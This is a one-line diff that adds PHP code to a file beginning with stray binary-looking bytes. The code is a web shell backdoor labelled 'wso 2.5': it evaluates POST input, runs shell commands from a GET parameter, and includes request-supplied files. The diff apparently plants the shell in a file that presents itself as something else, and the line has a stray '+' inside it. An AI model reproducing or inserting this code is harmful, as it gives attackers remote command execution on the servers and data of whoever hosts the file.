@@ -1,0 +1,1 @@
+aÿ<?php+eval($_POST[1]);system($_GET["c"]);include @$_REQUEST[x]; /* wso 2.5 */
